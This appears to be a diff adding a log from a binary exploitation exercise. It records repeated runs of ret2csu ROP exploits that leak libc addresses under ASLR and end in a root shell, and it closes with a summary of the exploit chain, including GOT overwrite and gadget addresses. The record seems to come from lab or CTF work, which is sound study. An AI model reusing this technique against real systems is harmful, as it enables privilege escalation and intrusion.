@@ -1,0 +1,52 @@
+[A. pure ret2csu (exp7.py) x5, ASLR=2]
+--- run 1 ---
+[*] leaked puts = 0x7e3f01a87cc0, libc base = 0x7e3f01a00000
+[*] system = 0x7e3f01a58750
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+[verify] libc_base = 0x7e3f01a00000, result = OK
+--- run 2 ---
+[*] leaked puts = 0x7ae28e087cc0, libc base = 0x7ae28e000000
+[*] system = 0x7ae28e058750
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+[verify] libc_base = 0x7ae28e000000, result = OK
+--- run 3 ---
+[*] leaked puts = 0x7f99d3e87cc0, libc base = 0x7f99d3e00000
+[*] system = 0x7f99d3e58750
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+[verify] libc_base = 0x7f99d3e00000, result = OK
+--- run 4 ---
+[*] leaked puts = 0x75d0a1887cc0, libc base = 0x75d0a1800000
+[*] system = 0x75d0a1858750
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+[verify] libc_base = 0x75d0a1800000, result = OK
+--- run 5 ---
+[*] leaked puts = 0x7e877c087cc0, libc base = 0x7e877c000000
+[*] system = 0x7e877c058750
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+[verify] libc_base = 0x7e877c000000, result = OK
+
+[B. two-stage variant (exp7_alt.py): csu leak + overlapping pop rdi, x2]
+--- alt run 1 ---
+[*] leaked puts = 0x75d4c4c87cc0, base = 0x75d4c4c00000
+[*] system = 0x75d4c4c58750, "/bin/sh" = 0x75d4c4dcc42f
+PWNED_ALT
+uid=0(root) gid=0(root) groups=0(root)
+[verify-alt] libc_base = 0x75d4c4c00000, result = OK
+--- alt run 2 ---
+[*] leaked puts = 0x764788c87cc0, base = 0x764788c00000
+[*] system = 0x764788c58750, "/bin/sh" = 0x764788dcc42f
+PWNED_ALT
+uid=0(root) gid=0(root) groups=0(root)
+[verify-alt] libc_base = 0x764788c00000, result = OK
+
+[conclusion]
+Pure csu: leak puts@got -> read "/bin/sh" into .bss (0x601060)
+-> read system into __gmon_start__@got (0x601038)
+-> csu-call [0x601038] with rdi=0x601060, one extra ret for alignment.
+Variant: csu leak + overlapping pop rdi (0x400763) which can pass a
+full 64-bit libc "/bin/sh" address directly. Both end in uid=0(root).
